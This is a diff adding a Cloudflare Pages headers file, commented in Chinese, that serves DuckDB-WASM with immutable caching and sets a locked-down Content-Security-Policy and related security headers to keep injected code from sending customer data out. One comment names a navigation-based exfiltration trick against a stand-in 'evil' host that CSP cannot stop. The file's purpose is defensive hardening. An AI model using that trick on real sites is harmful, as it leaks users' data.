@@ -1,0 +1,18 @@
+# Cloudflare Pages 會讀此檔。DuckDB wasm 以 gzip 儲存，執行期由 JS 解壓；
+# 設為 application/wasm 並長期不可變快取（升級 duckdb-wasm 時以 ?v= query 破壞快取）。
+/duckdb/*
+  Content-Type: application/wasm
+  Cache-Control: public, max-age=31536000, immutable
+
+# 全站安全標頭。核心是 CSP 的 connect-src 'self' blob: data:——只允許同源（載入
+# 自架的 duckdb wasm.gz）與本地 blob/data，不含任何外部來源，故即使程式遭注入也無法以
+# fetch/XHR/WebSocket/sendBeacon/<img>/外部 CSS 把客戶資料送出去。其餘指令對齊 DuckDB-WASM
+# 與 Web Worker 的實際需求：WebAssembly 編譯需 'wasm-unsafe-eval'；worker 與 wasm 經 blob URL
+# 載入需 blob:；AG Grid/Vite 會注入 <style> 故 style-src 需 'unsafe-inline'。
+# 註：CSP 無法擋頂層導頁式外送（window.location=evil?leak=…），如需連此封死請用 Chrome 企業政策。
+/*
+  Content-Security-Policy: default-src 'self'; script-src 'self' 'wasm-unsafe-eval' blob:; worker-src 'self' blob:; connect-src 'self' blob: data:; style-src 'self' 'unsafe-inline'; font-src 'self'; img-src 'self' data:; object-src 'none'; base-uri 'self'; form-action 'none'; frame-ancestors 'none'; manifest-src 'self'
+  X-Content-Type-Options: nosniff
+  Referrer-Policy: no-referrer
+  Permissions-Policy: geolocation=(), microphone=(), camera=(), usb=(), payment=()
+  Cross-Origin-Opener-Policy: same-origin
